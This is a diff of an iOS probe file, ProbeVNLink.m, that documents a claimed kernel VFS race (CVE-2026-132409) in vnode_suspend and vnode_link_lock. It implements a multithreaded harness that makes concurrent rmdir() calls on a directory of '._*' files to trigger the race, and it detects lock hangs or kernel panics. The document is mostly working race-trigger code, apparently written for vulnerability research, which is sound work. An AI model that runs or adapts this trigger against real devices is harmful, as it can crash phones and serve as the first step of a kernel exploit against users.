@@ -1,38 +1,38 @@
 // ProbeVNLink.m
 //
-// vnode_link_lock / vnode_suspend protocol probe -?CVE-2026-132409 candidate
+// vnode_link_lock / vnode_suspend protocol probe - CVE-2026-132409 candidate
 // (iOS 27.3 VFS rework: VL_SUSPENDED wait in vnode_link_lock, stricter
-//  vnode_suspend, vnode_drain_with_timeout, v_owner handling).
+//  vnode_suspend returning EBUSY, vnode_drain_with_timeout, v_owner handling).
 //
-// 27.0.1 / 27.2 (vulnerable) vs 27.3 (fixed) in one sentence:
-//   * old vnode_suspend() returned 0 (success) without setting VL_SUSPENDED
-//     when v_owner was already non-NULL (drain/suspend owned by someone else);
-//   * old vnode_link_lock() never looked at VL_SUSPENDED -?a thread that had
-//     already passed namei() could still take the link lock + iocount on a
-//     suspended vnode (vnode_hasmultipath via open(O_UNIQUE), unlink1, -?;
-//   * 27.3 makes vnode_suspend return EBUSY on VL_SUSPENDED|VL_DRAIN|
-//     VL_TERMINATE or v_owner != NULL, and makes vnode_link_lock sleep on
-//     &vp->v_iocount ("vnode_link_lock_suspended") until resume().
+// Old (27.0.1 / 27.2) code in rmdir_remove_orphaned_appleDouble() inlines
+// vnode_suspend() as:
 //
-// App-reachable trigger for vnode_suspend(): rmdir(2) on a directory that
-// contains only "._*" entries returns ENOTEMPTY, then the kernel calls
-// rmdir_remove_orphaned_appleDouble(), which does vnode_suspend(dir) ->
-// VNOP_OPEN/VNOP_READDIR -> unlink1("._*") -> vnode_resume(dir).
+//     if (unlocked v_lflag & VL_SUSPENDED) -> *restart_flag=1; return EBUSY;
+//     spin_lock(v_lock);
+//     if (v_owner == NULL) { v_lflag |= VL_SUSPENDED; v_owner = current; }
+//     unlock;
+//     return 0;            <-- when v_owner != NULL it silently returns SUCCESS
 //
-// App-reachable trigger for vnode_link_lock() on the same vnode:
-//   * open(dir, O_RDONLY | O_UNIQUE) -> namei() NAMEI_UNIQUE path ->
-//     vnode_hasmultipath() -> vnode_link_lock(dir)   [unless the FS early-outs
-//     directories without MNTK_DIR_HARDLINKS -?the capability probe says so]
-//   * unlink(dir) / rename of the directory when the FS path is not batched.
+// Two threads calling rmdir(2) on the SAME directory (only "._*" entries, so
+// both first get ENOTEMPTY) can both pass the unlocked VL_SUSPENDED check:
+// thread A sets v_owner=A; thread B then sees v_owner != NULL, skips setting
+// VL_SUSPENDED, yet still returns 0 and runs VNOP_OPEN / VNOP_READDIR /
+// unlink1("._*") / VNOP_CLOSE + retry VNOP_RMDIR concurrently WITHOUT holding
+// the suspension. 27.3 makes vnode_suspend return EBUSY(0x10) on
+// VL_SUSPENDED|VL_DRAIN|VL_TERMINATE or v_owner != NULL (caller sets
+// restart_flag and retries after tsleep("rm AD",1)), and makes
+// vnode_link_lock sleep on &vp->v_iocount ("vnode_link_lock_suspended") while
+// VL_SUSPENDED is set.
 //
-// ProbeVNLink()      : safe, single-threaded capability check. Confirms the
-//                      orphan-cleanup path is really taken on this volume and
-//                      which O_UNIQUE behaviour applies to dirs/files.
-// ProbeVNLinkRace()  : risky. Rebuilds a dir full of "._*" files in a loop and
-//                      rmdir()s it while other threads hammer O_UNIQUE opens /
-//                      unlink on the same path and O_UNIQUE open + rename/unlink
-//                      churn on a regular file. A vnode lifetime bug shows up as
-//                      a kernel panic or as a lock hang (watchdog STALL line).
+// ProbeVNLink()      : safe, single-threaded capability check.
+// ProbeVNLinkRace()  : risky. Every epoch rebuilds D with "._*" files, then
+//                      N worker threads are released together to call
+//                      rmdir(D) concurrently. Records per-epoch outcomes
+//                      (0 / ENOTEMPTY / EBUSY / ENOENT / other), counts
+//                      epochs where >= 2 rmdir() calls returned 0 (two
+//                      threads completed the orphan cleanup concurrently),
+//                      epoch latency (27.3 EBUSY retry sleeps ~1 tick) and
+//                      flags a hang with a watchdog.
 //
 // Everything happens inside the app's own Documents directory.
 
@@ -130,15 +130,15 @@ void ProbeVNLink(void) {
     [[ProbeLog shared] log:@"vnlink: A orphan-rmdir -> ret=%d errno=%d(%s) exists=%d  (%.0f us)",
         rA, eA, strerror(eA), existsA ? 1 : 0, dtA];
     if (rA == 0 && !existsA) {
-        [[ProbeLog shared] log:@"vnlink: A PATH HIT -?orphan appleDouble cleanup ran (vnode_suspend + unlink1 + retry rmdir)"];
+        [[ProbeLog shared] log:@"vnlink: A PATH HIT - orphan appleDouble cleanup ran (vnode_suspend + unlink1 + retry rmdir)"];
     } else if (eA == ENOTEMPTY) {
-        [[ProbeLog shared] log:@"vnlink: A NOT HIT -?rmdir returned ENOTEMPTY, appleDouble cleanup did not remove the files on this volume"];
+        [[ProbeLog shared] log:@"vnlink: A NOT HIT - rmdir returned ENOTEMPTY, appleDouble cleanup did not remove the files on this volume"];
     } else {
-        [[ProbeLog shared] log:@"vnlink: A unexpected result -?inspect before racing"];
+        [[ProbeLog shared] log:@"vnlink: A unexpected result - inspect before racing"];
     }
     if (existsA) vnl_wipe_orphans(dirA, 4);
 
-    // --- B: control -?normal file, rmdir must stay ENOTEMPTY
+    // --- B: control - normal file, rmdir must stay ENOTEMPTY
     mkdir(dirB, 0700);
     char nb[PATH_MAX];
     snprintf(nb, sizeof nb, "%s/normal.txt", dirB);
@@ -151,8 +151,6 @@ void ProbeVNLink(void) {
     unlink(nb); rmdir(dirB);
 
     // --- C: O_UNIQUE capability on the directory
-    //   fd returned  -> vnode_hasmultipath early-out for VDIR (no link_lock on dirs)
-    //   ENOTCAPABLE  -> vnode_hasmultipath ran getattr + vnode_link_lock(dir)
     mkdir(dirC, 0700);
     errno = 0;
     int fdC = open(dirC, O_RDONLY | O_UNIQUE);
@@ -179,122 +177,66 @@ void ProbeVNLink(void) {
     [[ProbeLog shared] log:@"vnlink: capability done"];
 }
 
-// ---- risky race probe -----------------------------------------------------
+// ---- risky race probe: concurrent rmdir(2) on the same directory -----------
 
-#define VNL_ORPHANS       64
-#define VNL_OPENERS       6
-#define VNL_UNLINKERS     2
-#define VNL_FILE_OPENERS  2
-#define VNL_STALL_SECS    6
+#define VNL_WORKERS       6
+#define VNL_ORPHANS       32
 #define VNL_MAX_SECS      25
-#define VNL_MAX_ROUNDS    6000
+#define VNL_MAX_EPOCHS    500000
+#define VNL_DONE_TIMEOUT  2.0
 
 static char g_vnl_dir[PATH_MAX];
-static char g_vnl_file[PATH_MAX];
-static char g_vnl_file2[PATH_MAX];
 static char g_vnl_parent[PATH_MAX];
 
 static atomic_int g_vnl_stop;
-static atomic_int g_vnl_rounds;
-static atomic_int g_vnl_rmdir_ok;
-static atomic_int g_vnl_rmdir_err;
-static atomic_int g_vnl_rmdir_errno;
-static atomic_int g_vnl_open_fd;
-static atomic_int g_vnl_open_enotcap;
-static atomic_int g_vnl_open_enoent;
-static atomic_int g_vnl_open_other;
-static atomic_int g_vnl_open_lasterr;
-static atomic_int g_vnl_unlink_enoent;
-static atomic_int g_vnl_unlink_eperm;
-static atomic_int g_vnl_unlink_eisdir;
-static atomic_int g_vnl_unlink_other;
-static atomic_int g_vnl_unlink_lasterr;
-static atomic_int g_vnl_file_ok;
-static atomic_int g_vnl_file_err;
-static atomic_int g_vnl_file_other;
-static atomic_int g_vnl_racer_running;
+static atomic_int g_vnl_go;          // epoch number released to workers
+static atomic_int g_vnl_done;        // workers finished in current epoch
+static atomic_int g_vnl_epoch_ok;
+static atomic_int g_vnl_epoch_enotempty;
+static atomic_int g_vnl_epoch_ebusy;
+static atomic_int g_vnl_epoch_enoent;
+static atomic_int g_vnl_epoch_other;
+static atomic_int g_vnl_tot_ok;
+static atomic_int g_vnl_tot_enotempty;
+static atomic_int g_vnl_tot_ebusy;
+static atomic_int g_vnl_tot_enoent;
+static atomic_int g_vnl_tot_other;
+static atomic_int g_vnl_epochs;
+static atomic_int g_vnl_multi_ok_epochs;   // epochs with >= 2 rmdir() returning 0
+static atomic_int g_vnl_slow_epochs;       // epochs slower than 5 ms
+static atomic_int g_vnl_multi_logged;
 
-static void *vnl_racer(void *arg) {
+static void *vnl_worker(void *arg) {
     (void)arg;
-    atomic_store(&g_vnl_racer_running, 1);
-    for (int r = 0; r < VNL_MAX_ROUNDS && !atomic_load(&g_vnl_stop); r++) {
-        // The previous round's rmdir() removes the directory once the orphan
-        // cleanup succeeds - recreate it before every round.
-        mkdir(g_vnl_dir, 0700);
-        vnl_fill_orphans(g_vnl_dir, VNL_ORPHANS);
+    int last = 0;
+    for (;;) {
+        int g = atomic_load(&g_vnl_go);
+        if (g == last) {
+            if (atomic_load(&g_vnl_stop)) break;
+            usleep(50);
+            continue;
+        }
+        last = g;
         errno = 0;
         int rr = rmdir(g_vnl_dir);
         int ee = errno;
         if (rr == 0) {
-            atomic_fetch_add(&g_vnl_rmdir_ok, 1);
+            atomic_fetch_add(&g_vnl_epoch_ok, 1);
+            atomic_fetch_add(&g_vnl_tot_ok, 1);
+        } else if (ee == ENOTEMPTY) {
+            atomic_fetch_add(&g_vnl_epoch_enotempty, 1);
+            atomic_fetch_add(&g_vnl_tot_enotempty, 1);
+        } else if (ee == EBUSY) {
+            atomic_fetch_add(&g_vnl_epoch_ebusy, 1);
+            atomic_fetch_add(&g_vnl_tot_ebusy, 1);
+        } else if (ee == ENOENT) {
+            atomic_fetch_add(&g_vnl_epoch_enoent, 1);
+            atomic_fetch_add(&g_vnl_tot_enoent, 1);
         } else {
-            atomic_fetch_add(&g_vnl_rmdir_err, 1);
-            atomic_store(&g_vnl_rmdir_errno, ee);
-            // rmdir did not take the orphan path (or lost a race): clear and retry
-            vnl_wipe_orphans(g_vnl_dir, VNL_ORPHANS);
+            atomic_fetch_add(&g_vnl_epoch_other, 1);
+            atomic_fetch_add(&g_vnl_tot_other, 1);
         }
-        atomic_fetch_add(&g_vnl_rounds, 1);
-    }
-    atomic_store(&g_vnl_racer_running, 0);
-    return NULL;
-}
-
-static void *vnl_opener(void *arg) {
-    (void)arg;
-    while (!atomic_load(&g_vnl_stop)) {
-        errno = 0;
-        int fd = open(g_vnl_dir, O_RDONLY | O_UNIQUE);
-        if (fd >= 0) {
-            atomic_fetch_add(&g_vnl_open_fd, 1);
-            close(fd);
-        } else {
-            int e = errno;
-            atomic_store(&g_vnl_open_lasterr, e);
-            if (e == ENOTCAPABLE) atomic_fetch_add(&g_vnl_open_enotcap, 1);
-            else if (e == ENOENT) atomic_fetch_add(&g_vnl_open_enoent, 1);
-            else atomic_fetch_add(&g_vnl_open_other, 1);
-        }
-    }
-    return NULL;
-}
-
-static void *vnl_unlinker(void *arg) {
-    (void)arg;
-    while (!atomic_load(&g_vnl_stop)) {
-        errno = 0;
-        int rr = unlink(g_vnl_dir);
-        if (rr != 0) {
-            int e = errno;
-            atomic_store(&g_vnl_unlink_lasterr, e);
-            if (e == ENOENT) atomic_fetch_add(&g_vnl_unlink_enoent, 1);
-            else if (e == EPERM) atomic_fetch_add(&g_vnl_unlink_eperm, 1);
-            else if (e == EISDIR) atomic_fetch_add(&g_vnl_unlink_eisdir, 1);
-            else atomic_fetch_add(&g_vnl_unlink_other, 1);
-        }
-    }
-    return NULL;
-}
-
-// Regular-file churn: O_UNIQUE open (vnode_link_lock) racing rename/unlink/create.
-static void *vnl_file_opener(void *arg) {
-    (void)arg;
-    while (!atomic_load(&g_vnl_stop)) {
-        errno = 0;
-        int fd = open(g_vnl_file, O_RDONLY | O_UNIQUE);
-        if (fd >= 0) { atomic_fetch_add(&g_vnl_file_ok, 1); close(fd); }
-        else if (errno == ENOTCAPABLE) atomic_fetch_add(&g_vnl_file_err, 1);
-        else if (errno != ENOENT) atomic_fetch_add(&g_vnl_file_other, 1);
-    }
-    return NULL;
-}
-
-static void *vnl_file_churn(void *arg) {
-    (void)arg;
-    while (!atomic_load(&g_vnl_stop)) {
-        rename(g_vnl_file, g_vnl_file2);
-        rename(g_vnl_file2, g_vnl_file);
-        unlink(g_vnl_file);
-        vnl_create(g_vnl_file, 1);
+        atomic_fetch_add(&g_vnl_done, 1);
     }
     return NULL;
 }
@@ -309,85 +251,120 @@ void ProbeVNLinkRace(void) {
 
     strlcpy(g_vnl_parent, base.UTF8String, sizeof g_vnl_parent);
     snprintf(g_vnl_dir, sizeof g_vnl_dir, "%s/d", g_vnl_parent);
-    snprintf(g_vnl_file, sizeof g_vnl_file, "%s/f", g_vnl_parent);
-    snprintf(g_vnl_file2, sizeof g_vnl_file2, "%s/f2", g_vnl_parent);
-    mkdir(g_vnl_dir, 0700);
-    vnl_create(g_vnl_file, 1);
 
     atomic_store(&g_vnl_stop, 0);
-    atomic_store(&g_vnl_rounds, 0);
-    atomic_store(&g_vnl_rmdir_ok, 0);
-    atomic_store(&g_vnl_rmdir_err, 0);
-    atomic_store(&g_vnl_rmdir_errno, 0);
-    atomic_store(&g_vnl_open_fd, 0);
-    atomic_store(&g_vnl_open_enotcap, 0);
-    atomic_store(&g_vnl_open_enoent, 0);
-    atomic_store(&g_vnl_open_other, 0);
-    atomic_store(&g_vnl_open_lasterr, 0);
-    atomic_store(&g_vnl_unlink_enoent, 0);
-    atomic_store(&g_vnl_unlink_eperm, 0);
-    atomic_store(&g_vnl_unlink_eisdir, 0);
-    atomic_store(&g_vnl_unlink_other, 0);
-    atomic_store(&g_vnl_unlink_lasterr, 0);
-    atomic_store(&g_vnl_file_ok, 0);
-    atomic_store(&g_vnl_file_err, 0);
-    atomic_store(&g_vnl_file_other, 0);
-    atomic_store(&g_vnl_racer_running, 0);
+    atomic_store(&g_vnl_go, 0);
+    atomic_store(&g_vnl_done, 0);
+    atomic_store(&g_vnl_epoch_ok, 0);
+    atomic_store(&g_vnl_epoch_enotempty, 0);
+    atomic_store(&g_vnl_epoch_ebusy, 0);
+    atomic_store(&g_vnl_epoch_enoent, 0);
+    atomic_store(&g_vnl_epoch_other, 0);
+    atomic_store(&g_vnl_tot_ok, 0);
+    atomic_store(&g_vnl_tot_enotempty, 0);
+    atomic_store(&g_vnl_tot_ebusy, 0);
+    atomic_store(&g_vnl_tot_enoent, 0);
+    atomic_store(&g_vnl_tot_other, 0);
+    atomic_store(&g_vnl_epochs, 0);
+    atomic_store(&g_vnl_multi_ok_epochs, 0);
+    atomic_store(&g_vnl_slow_epochs, 0);
+    atomic_store(&g_vnl_multi_logged, 0);
 
-    [[ProbeLog shared] log:@"vnlink-race: start orphans=%d openers=%d unlinkers=%d file_openers=%d max=%ds",
-        VNL_ORPHANS, VNL_OPENERS, VNL_UNLINKERS, VNL_FILE_OPENERS, VNL_MAX_SECS];
+    [[ProbeLog shared] log:@"vnlink-race: start concurrent-rmdir workers=%d orphans=%d max=%ds",
+        VNL_WORKERS, VNL_ORPHANS, VNL_MAX_SECS];
+    [[ProbeLog shared] log:@"vnlink-race: hypothesis: old vnode_suspend returns 0 when v_owner!=NULL -> 2+ rmdir() can clean the same dir concurrently"];
 
-    pthread_t racer;
-    pthread_t openers[VNL_OPENERS], unlinkers[VNL_UNLINKERS], fopeners[VNL_FILE_OPENERS], fchurn;
-    int n_open = 0, n_unlink = 0, n_fopen = 0;
-    pthread_create(&racer, NULL, vnl_racer, NULL);
-    for (int i = 0; i < VNL_OPENERS; i++) if (pthread_create(&openers[i], NULL, vnl_opener, NULL) == 0) n_open++;
-    for (int i = 0; i < VNL_UNLINKERS; i++) if (pthread_create(&unlinkers[i], NULL, vnl_unlinker, NULL) == 0) n_unlink++;
-    for (int i = 0; i < VNL_FILE_OPENERS; i++) if (pthread_create(&fopeners[i], NULL, vnl_file_opener, NULL) == 0) n_fopen++;
-    pthread_create(&fchurn, NULL, vnl_file_churn, NULL);
-    [[ProbeLog shared] log:@"vnlink-race: threads racer=1 openers=%d unlinkers=%d file_openers=%d churn=1",
-        n_open, n_unlink, n_fopen];
+    pthread_t th[VNL_WORKERS];
+    int started = 0;
+    for (int i = 0; i < VNL_WORKERS; i++) {
+        if (pthread_create(&th[i], NULL, vnl_worker, NULL) == 0) started++;
+    }
+    if (started == 0) { [[ProbeLog shared] log:@"vnlink-race: no worker thread created"]; return; }
+    [[ProbeLog shared] log:@"vnlink-race: %d workers created", started];
 
-    int last = 0, stall = 0, tread = 0, ended_early = 0;
-    for (int s = 0; s < VNL_MAX_SECS; s++) {
-        sleep(1);
-        int now = atomic_load(&g_vnl_rounds);
-        tread = atomic_load(&g_vnl_racer_running);
-        if (now == last) stall++; else stall = 0;
-        last = now;
-        if (s % 5 == 4 || stall >= 3) {
-            [[ProbeLog shared] log:@"vnlink-race: t=%ds rounds=%d ok=%d err=%d(errno=%d) open{fd=%d,cap=%d,enoent=%d,other=%d,last=%d} unlink{enoent=%d,eperm=%d,eisdir=%d,other=%d,last=%d} file{ok=%d,other=%d} racer=%d stall=%d",
-                s + 1, now,
-                atomic_load(&g_vnl_rmdir_ok), atomic_load(&g_vnl_rmdir_err), atomic_load(&g_vnl_rmdir_errno),
-                atomic_load(&g_vnl_open_fd), atomic_load(&g_vnl_open_enotcap), atomic_load(&g_vnl_open_enoent),
-                atomic_load(&g_vnl_open_other), atomic_load(&g_vnl_open_lasterr),
-                atomic_load(&g_vnl_unlink_enoent), atomic_load(&g_vnl_unlink_eperm),
-                atomic_load(&g_vnl_unlink_eisdir), atomic_load(&g_vnl_unlink_other), atomic_load(&g_vnl_unlink_lasterr),
-                atomic_load(&g_vnl_file_ok), atomic_load(&g_vnl_file_other), tread, stall];
+    double t_start = vnl_now();
+    double t_last_log = t_start;
+    int epoch = 0, aborted = 0;
+    double slow_sum_us = 0.0;
+
+    while (!atomic_load(&g_vnl_stop)) {
+        double now = vnl_now();
+        if (now - t_start >= VNL_MAX_SECS || epoch >= VNL_MAX_EPOCHS) break;
+
+        // rebuild directory with only "._*" entries
+        mkdir(g_vnl_dir, 0700);
+        vnl_fill_orphans(g_vnl_dir, VNL_ORPHANS);
+
+        atomic_store(&g_vnl_epoch_ok, 0);
+        atomic_store(&g_vnl_epoch_enotempty, 0);
+        atomic_store(&g_vnl_epoch_ebusy, 0);
+        atomic_store(&g_vnl_epoch_enoent, 0);
+        atomic_store(&g_vnl_epoch_other, 0);
+        atomic_store(&g_vnl_done, 0);
+
+        epoch++;
+        double t_go = vnl_now();
+        atomic_store(&g_vnl_go, epoch);     // release all workers together
+
+        int done = 0;
+        while ((done = atomic_load(&g_vnl_done)) < started &&
+               (vnl_now() - t_go) < VNL_DONE_TIMEOUT) {
+            usleep(100);
         }
-        if (tread == 0 && now >= VNL_MAX_ROUNDS) break;
-        if (stall >= VNL_STALL_SECS) {
-            [[ProbeLog shared] log:@"vnlink-race: STALL -?racer made no progress for %ds (possible vnode lock hang)", VNL_STALL_SECS];
-            ended_early = 1;
+        double dur_us = (vnl_now() - t_go) * 1e6;
+        if (done < started) {
+            [[ProbeLog shared] log:@"vnlink-race: STALL epoch=%d done=%d/%d after %.1fs (possible vnode lock hang / panic-in-progress)",
+                epoch, done, started, VNL_DONE_TIMEOUT];
+            aborted = 1;
             break;
         }
-    }
-    atomic_store(&g_vnl_stop, 1);
-    if (!ended_early) {
-        pthread_join(racer, NULL);
-        for (int i = 0; i < n_open; i++) pthread_join(openers[i], NULL);
-        for (int i = 0; i < n_unlink; i++) pthread_join(unlinkers[i], NULL);
-        for (int i = 0; i < n_fopen; i++) pthread_join(fopeners[i], NULL);
-        pthread_join(fchurn, NULL);
-    } else {
-        [[ProbeLog shared] log:@"vnlink-race: stall path -?not joining stuck threads; returning to queue"];
+        atomic_fetch_add(&g_vnl_epochs, 1);
+        int eok = atomic_load(&g_vnl_epoch_ok);
+        if (dur_us > 5000.0) {
+            atomic_fetch_add(&g_vnl_slow_epochs, 1);
+            slow_sum_us += dur_us;
+        }
+        if (eok >= 2) {
+            atomic_fetch_add(&g_vnl_multi_ok_epochs, 1);
+            if (atomic_fetch_add(&g_vnl_multi_logged, 1) < 20) {
+                [[ProbeLog shared] log:@"vnlink-race: MULTI-RMDIR-OK epoch=%d ok=%d enotempty=%d ebusy=%d enoent=%d other=%d dur=%.0fus  <-- >=2 rmdir returned 0 (concurrent orphan cleanup)",
+                    epoch, eok,
+                    atomic_load(&g_vnl_epoch_enotempty), atomic_load(&g_vnl_epoch_ebusy),
+                    atomic_load(&g_vnl_epoch_enoent), atomic_load(&g_vnl_epoch_other), dur_us];
+            }
+        }
+
+        if (access(g_vnl_dir, F_OK) == 0) {
+            vnl_wipe_orphans(g_vnl_dir, VNL_ORPHANS);
+        }
+
+        double tl = vnl_now();
+        if (tl - t_last_log >= 5.0) {
+            t_last_log = tl;
+            [[ProbeLog shared] log:@"vnlink-race: t=%.0fs epoch=%d tot{ok=%d,enotempty=%d,ebusy=%d,enoent=%d,other=%d} multi_ok_epochs=%d slow_epochs=%d last_dur=%.0fus",
+                tl - t_start, epoch,
+                atomic_load(&g_vnl_tot_ok), atomic_load(&g_vnl_tot_enotempty),
+                atomic_load(&g_vnl_tot_ebusy), atomic_load(&g_vnl_tot_enoent),
+                atomic_load(&g_vnl_tot_other),
+                atomic_load(&g_vnl_multi_ok_epochs), atomic_load(&g_vnl_slow_epochs), dur_us];
+        }
     }
 
-    [[ProbeLog shared] log:@"vnlink-race: done rounds=%d rmdir_ok=%d rmdir_err=%d open{fd=%d,cap=%d,enoent=%d,other=%d} unlink{enoent=%d,eperm=%d,eisdir=%d,other=%d,last=%d} file{ok=%d,other=%d} early=%d",
-        atomic_load(&g_vnl_rounds), atomic_load(&g_vnl_rmdir_ok), atomic_load(&g_vnl_rmdir_err),
-        atomic_load(&g_vnl_open_fd), atomic_load(&g_vnl_open_enotcap), atomic_load(&g_vnl_open_enoent),
-        atomic_load(&g_vnl_open_other),
-        atomic_load(&g_vnl_unlink_enoent), atomic_load(&g_vnl_unlink_eperm),
-        atomic_load(&g_vnl_unlink_eisdir), atomic_load(&g_vnl_unlink_other), atomic_load(&g_vnl_unlink_lasterr),
-        atomic_load(&g_vnl_file_ok), atomic_load(&g_vnl_file_other), ended_early];
+    atomic_store(&g_vnl_stop, 1);
+    atomic_store(&g_vnl_go, epoch + 1);
+    if (!aborted) {
+        for (int i = 0; i < started; i++) pthread_join(th[i], NULL);
+    } else {
+        [[ProbeLog shared] log:@"vnlink-race: stall path - not joining stuck threads; returning to queue"];
+    }
+
+    [[ProbeLog shared] log:@"vnlink-race: done epochs=%d tot{ok=%d,enotempty=%d,ebusy=%d,enoent=%d,other=%d} multi_ok_epochs=%d slow_epochs=%d avg_slow_us=%.0f aborted=%d",
+        epoch,
+        atomic_load(&g_vnl_tot_ok), atomic_load(&g_vnl_tot_enotempty),
+        atomic_load(&g_vnl_tot_ebusy), atomic_load(&g_vnl_tot_enoent),
+        atomic_load(&g_vnl_tot_other),
+        atomic_load(&g_vnl_multi_ok_epochs), atomic_load(&g_vnl_slow_epochs),
+        atomic_load(&g_vnl_slow_epochs) ? slow_sum_us / atomic_load(&g_vnl_slow_epochs) : 0.0,
+        aborted];
+    [fm removeItemAtPath:base error:nil];
 }
